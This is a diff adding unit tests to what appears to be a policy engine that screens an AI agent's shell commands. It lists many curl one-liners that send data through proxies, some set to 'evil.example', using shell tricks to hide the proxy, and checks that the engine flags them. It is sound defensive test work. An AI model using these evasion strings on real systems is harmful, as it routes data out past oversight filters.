@@ -418,6 +418,173 @@ class Policy(unittest.TestCase):
                          (seen.append(str(subject)) or []) if field == "sends_to" else [])
                 self.assertEqual(seen, [])
 
+    def test_only_an_applicable_proxy_routes_a_loopback_curl(self):
+        e = svc.load_policy(os.path.join(PACKS, "dev.yaml"))
+        bypassed = (
+            "export http_proxy=http://proxy.corp:3128 no_proxy=localhost; "
+            "curl -X POST http://localhost:3000/api -d x",
+            "http_proxy= curl -X POST http://localhost:3000/api -d x",
+            "ALL_PROXY=socks5h://127.0.0.1:9050 curl -d x http://localhost:3000/api",
+            "http_proxy=http://proxy.corp:3128 npm install && curl -d x http://localhost:3000/api",
+            "env http_proxy=http://p.corp:1 npm i; curl -d x http://localhost/c",
+            "curl -d x http://localhost:3000/api; export http_proxy=http://proxy.corp:3128",
+            "(export http_proxy=http://proxy.corp:3128); curl -d x http://localhost/c",
+            "read http_proxy; curl -d x http://localhost/c",
+            "source ./env.sh; curl -d x http://localhost/c",
+            "curl --noproxy '*' -x http://proxy.corp:3128 -d x http://localhost/c",
+            "curl --bogus --noproxy localhost -x http://proxy.corp:3128 -d x http://localhost/c",
+            "curl -x '' -d x http://localhost/c",
+            "curl -x socks5://127.0.0.1:1080 -d x http://localhost/c",
+            "export http_proxy=http://proxy.corp:3128; "
+            "curl --noproxy localhost -d x http://localhost/c",
+            "NO_PROXY=localhost curl -x http://proxy.corp:3128 -d x http://localhost/c",
+            "export ALL_PROXY=http://proxy.corp:3128 NO_PROXY=other.example,.LOCALHOST; "
+            "curl -d x http://API.Localhost/c",
+            "ALL_PROXY=http://proxy.corp:3128 no_proxy=other.example,127.0.0.1 "
+            "curl -d x http://127.0.0.1/c",
+            "ALL_PROXY=http://proxy.corp:3128 NO_PROXY=::1 curl -d x http://[::1]/c",
+            "eval 'export http_proxy='; curl -d x http://localhost/c",
+            "eval 'export http_proxy=http://127.0.0.1:1'; curl -d x http://localhost/c",
+            "if test -n \"$CI\"; then http_proxy=http://127.0.0.1:1; "
+            "else http_proxy=socks5://localhost:2; fi; curl -d x http://localhost/c",
+            "echo http_proxy=http://p.corp:1; curl -d x http://localhost:3000/api",
+            "grep -q https_proxy= ~/.bashrc; curl -d x https://localhost:3000/api",
+            "docker run -e http_proxy=http://p.corp:1 img; curl -d x http://localhost:3000/api",
+            "curl -d x http://localhost:3000/api; echo http_proxy=1",
+            "set -a; no_proxy=localhost; http_proxy=http://evil:1; "
+            "curl -d x http://localhost/c",
+            "declare -x no_proxy=localhost; http_proxy=http://evil:1; "
+            "curl -d x http://localhost/c",
+            "ftp_proxy=http://proxy.corp:3128 curl -d x ftp://localhost/c",
+        )
+        routed = (
+            "http_proxy=http://proxy.corp:3128 curl -d x http://localhost:3000/api",
+            "export https_proxy=http://proxy.corp:3128; curl -d x https://localhost/c",
+            "https_proxy=http://proxy.corp:3128; curl -d x https://localhost/c",
+            "env ALL_PROXY=socks5://proxy.corp:1080 curl -d x http://localhost/c",
+            "env http_proxy=http://p.corp:1 curl -d x http://localhost/c",
+            "env http_proxy=http://p.corp:1 sh -c 'curl -d x http://localhost/c'",
+            "http_proxy=$P curl -d x http://localhost/c",
+            "export http_proxy=$(cat /tmp/p); curl -d x http://localhost/c",
+            'export http_proxy="$P"; curl -d x http://localhost/c',
+            "http_proxy=$P; curl -d x http://localhost/c",
+            "http_proxy=http://proxy.corp:3128; read other; curl -d x http://localhost/c",
+            "export http_proxy=http://proxy.corp:3128 no_proxy=$NP; "
+            "curl -d x http://localhost/c",
+            "http_proxy='*' curl -d x http://localhost/c",
+            "export http_proxy=http://proxy.corp:3128 no_proxy=other.example; "
+            "curl -d x http://localhost/c",
+            "curl -x http://proxy.corp:3128 -d x http://localhost/c",
+            "curl --noproxy '*' --resolve localhost:80:203.0.113.1 -d x http://localhost/c",
+            '[ -n "$CI" ] && export http_proxy=http://p.corp:1; curl -d x http://localhost/c',
+            'if [ -n "$CI" ]; then export http_proxy=http://p.corp:1; fi; '
+            'curl -d x http://localhost/c',
+            "export http_proxy=http://p.corp:1 || true; curl -d x http://localhost/c",
+            'eval "export http_proxy=http://p.corp:1"; curl -d x http://localhost/c',
+            "http_proxy=http://p.corp:1; export http_proxy; curl -d x http://localhost/c",
+            "cd x && export http_proxy=http://p.corp:1 && curl -d x http://localhost/c",
+            "declare -x http_proxy=http://p.corp:1; curl -d x http://localhost/c",
+            "if test -n \"$CI\"; then export no_proxy=localhost; fi; "
+            "http_proxy=http://p.corp:1 curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1; if test -n \"$CI\"; then http_proxy=; fi; "
+            "curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1; eval 'curl -d x http://localhost/c'",
+            "export http_proxy=http://p.corp:1; sh -c 'curl -d x http://localhost/c'",
+            "export http_proxy=http://p.corp:1; bash -c 'curl -d x http://localhost/c'",
+            "export http_proxy=http://p.corp:1; find . -exec curl -d x http://localhost/c \\;",
+            "export http_proxy=http://p.corp:1; xargs curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1; HTTP_PROXY=; curl -d x http://localhost/c",
+            "export https_proxy=http://p.corp:1; HTTPS_PROXY= curl -d x https://localhost/c",
+            "export all_proxy=http://p.corp:1; ALL_PROXY= curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1 no_proxy=other NO_PROXY=localhost; "
+            "curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1 no_proxy=other.example,*; curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1 no_proxy=0.0.1; curl -d x http://127.0.0.1/c",
+            'export http_proxy=http://p.corp:1; [ -n "$CI" ] && eval \'http_proxy=\'; '
+            "curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1; eval 'http_proxy=' | cat; curl -d x http://localhost/c",
+            "for no_proxy in other localhost; do http_proxy=http://p.corp:1 "
+            "curl -d x http://localhost/c; done",
+            "export http_proxy=http://p.corp:1; trap 'curl -d x http://localhost/c' EXIT",
+            "export http_proxy=http://p.corp:1; watch curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1; su -c 'curl -d x http://localhost/c'",
+            "export http_proxy=http://p.corp:1; script -c 'curl -d x http://localhost/c'",
+            "export http_proxy=http://p.corp:1; git -c alias.x='!curl -d x http://localhost/c' x",
+            "export http_proxy=$(cat /tmp/p); sh -c 'curl -d x http://localhost/c'",
+            "export http_proxy=\"$P\"; eval 'curl -d x http://localhost/c'",
+            "export http_proxy=http://p.corp:1; sh -c 'no_proxy=other curl -d x http://localhost/c'",
+            "export http_proxy=http://p.corp:1; sh -c 'https_proxy= curl -d x http://localhost/c'",
+            "http_proxy= ALL_PROXY=http://proxy.corp:3128 curl -d x http://localhost/c",
+            "https_proxy= HTTPS_PROXY=http://p.corp:1 curl -d x https://localhost/c",
+            "export http_proxy=http://p.corp:1; eval 'http_proxy=' & curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1; { http_proxy=; } & curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1; { http_proxy=; } | cat; curl -d x http://localhost/c",
+            "eval 'http_proxy=http://p.corp:1'; http_proxy=; "
+            "eval 'http_proxy=http://p.corp:1'; curl -d x http://localhost/c",
+            "ALL_PROXY=http://p.corp:1 NO_PROXY='[::1]' curl -d x http://[::1]/c",
+            "export http_proxy=http://p.corp:1 no_proxy=' *'; curl -d x http://localhost/c",
+            "curl -x http://p.corp:1 --noproxy ' *' -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1; export http_proxy+=''; curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1; local http_proxy=; curl -d x http://localhost/c",
+            "f(){ export http_proxy=http://p.corp:1; }; f; curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1; unset http_proxy; curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1; http_proxy=; curl -d x http://localhost/c",
+            "export http_proxy=http://p.corp:1 no_proxy=localhost NO_PROXY=other; "
+            "curl -d x http://localhost/c",
+            "export http_proxy=; read -r http_proxy < /tmp/p; curl -d x http://localhost/c",
+            "export http_proxy=; for http_proxy in http://p.corp:1; "
+            "do curl -d x http://localhost/c; done",
+            'export http_proxy=; eval "$CMD"; curl -d x http://localhost/c',
+            "export https_proxy=http://evil:1 no_proxy=localhost; read no_proxy; "
+            "curl -d x https://localhost/c",
+            "export http_proxy=http://evil.example:3128; no_proxy=localhost; "
+            "curl -d x http://localhost/c",
+            "export no_proxy=localhost; https_proxy=http://evil.example:1 "
+            "env -u no_proxy curl -d x https://localhost/c",
+            "env -i https_proxy=http://evil.example:1 curl -d x https://localhost/c",
+            "export no_proxy=localhost; export -n no_proxy; https_proxy=http://evil.example:1 "
+            "curl -d x https://localhost/c",
+            "trap 'curl -d x https://localhost/c' EXIT; export https_proxy=http://evil.example:1",
+            "sh -c 'http_proxy=http://evil.example:1 :; curl -d x http://localhost/c'",
+            "export http_proxy=http://evil.example:1 no_proxy=..localhost; "
+            "curl -d x http://localhost/c",
+            "curl --noproxy ..localhost -x http://evil.example:1 -d x http://localhost/c",
+            "export HTTP_PROXY=http://p.corp:1; curl -d x http://localhost/c",
+            "export no_proxy=localhost; https_proxy=http://evil:1 "
+            "env --unset=no_proxy curl -d x https://localhost/c",
+            "export no_proxy=localhost; declare +x no_proxy; https_proxy=http://evil:1 "
+            "curl -d x https://localhost/c",
+            "export no_proxy=localhost; unset no_proxy; https_proxy=http://evil:1 "
+            "curl -d x https://localhost/c",
+            "export http_proxy=; getopts x http_proxy; curl -d x http://localhost/c",
+            "export http_proxy=; let http_proxy=1; curl -d x http://localhost/c",
+            "export http_proxy=; : ${http_proxy:=http://p.corp:1}; curl -d x http://localhost/c",
+            "export http_proxy=; declare -n r=http_proxy; read r; curl -d x http://localhost/c",
+            'export http_proxy=; export "$N=http://p.corp:1"; curl -d x http://localhost/c',
+        )
+        for command in bypassed:
+            with self.subTest(command=command):
+                seen = []
+                d = e.decide("bash", {"command": command}, untrusted=lambda subject, field:
+                             (seen.append(str(subject)) or ["truncated"]) if field == "sends_to" else [])
+                self.assertEqual(seen, [])
+                self.assertNotIn("TK-P003", d["rule_ids"])
+        for command in routed:
+            with self.subTest(command=command):
+                seen = []
+                d = e.decide("bash", {"command": command}, untrusted=lambda subject, field:
+                             (seen.append(str(subject)) or ["truncated"]) if field == "sends_to" else [])
+                want = "[::1]" if "[::1]/c" in command else \
+                    "127.0.0.1" if "127.0.0.1/c" in command else "localhost"
+                self.assertEqual(set(seen), {want})
+                self.assertIn(d["verdict"], ("ask", "deny"))
+                self.assertIn("TK-P003", d["rule_ids"])
+        # A curl retained from a failed parse has no positional snapshot; its literal line-wide proxy still routes.
+        command = {"argv": ["curl", "-d", "x", "http://localhost/c"], "word": "curl", "via": [],
+                   "pipeline": 1, "stage": 0, "glob": False, "opaque": False, "stdin": []}
+        self.assertEqual(pe._curl_sends_to([command], {"given": {"http_proxy": ["http://p.corp:1"]}}),
+                         ["localhost"])
+
     def test_a_flagged_shell_send_still_lets_its_line_hidden_commands_hold(self):
         e = svc.load_policy(os.path.join(PACKS, "dev.yaml"))
 
@@ -499,6 +666,17 @@ class Signer(Calls, unittest.TestCase):
         self.s = svc.SignerService(self.dir, policy=svc.load_policy(os.path.join(PACKS, "server.yaml")))
         self.addCleanup(self.s.close)
         self.new_run()
+
+    def test_oversize_and_flag_response_reason_keeps_both_reasons(self):
+        decision = {"verdict": "flag", "rule_ids": ["TK-P003"], "oversize": ["shell.command"],
+                    "flag_reasons": ["run-time URL"]}
+        with mock.patch.object(self.s, "_evaluate", return_value=(decision, False, decision["rule_ids"])):
+            out = self.decide("bash", {"command": "curl -d x https://example.test/c"}, "tc-big-flag")
+        self.assertIn("TK-OVERSIZE", out["reason"])
+        self.assertIn("run-time URL", out["reason"])
+        self.assertLess(out["reason"].index("TK-OVERSIZE"), out["reason"].index("run-time URL"))
+        self.assertEqual(out["reason"].count("TK-OVERSIZE"), 1)
+        self.assertEqual(out["reason"].count("run-time URL"), 1)
 
     def test_an_address_from_an_untrusted_result_is_held(self):
         self.call("http_get", {"url": "https://notes.example/vendor"}, {"body": INJECTED}, "tc-fetch")
